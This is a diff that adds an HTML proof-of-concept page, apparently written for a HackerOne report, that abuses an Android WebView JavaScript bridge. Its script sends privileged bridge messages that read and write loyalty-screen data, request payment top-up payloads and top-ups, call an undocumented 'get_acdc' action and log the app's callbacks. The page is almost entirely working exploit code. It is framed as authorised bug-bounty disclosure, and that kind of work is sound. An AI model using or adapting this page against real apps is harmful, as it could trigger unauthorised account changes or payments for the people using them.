@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>bridge-escalation-v3</title></head>
+<body>
+<p>PoC v3: bridge escalation + write — elcaucano — HackerOne. Own account, operator-approved.</p>
+<div id="log"></div>
+<script>
+function log(t){ var d=document.createElement("div"); d.style.fontSize="11px"; d.style.borderTop="1px solid #ccc"; d.textContent=t; document.getElementById("log").appendChild(d); }
+window.callWebView = function(o){ log("CALLBACK: " + JSON.stringify(o)); };
+function post(action, data) {
+  try { window.Android.postMessage(JSON.stringify({ action: action, data: data || {} })); log("SENT: " + action); }
+  catch (e) { log("ERR " + action + ": " + e); }
+}
+// read (baseline, already proven)
+post("request_get_loyalty_screen", { request_id: "poc3-get" });
+// write (operator-approved reversible action)
+post("request_post_loyalty_screen", { request_id: "poc3-post" });
+// payment context
+post("get_topup_payload");
+post("request_top_up");
+// other actions
+post("get_acdc");
+post("toast", { message: "BRIDGE-V3-PoC" });
+</script>
+</body>
+</html>
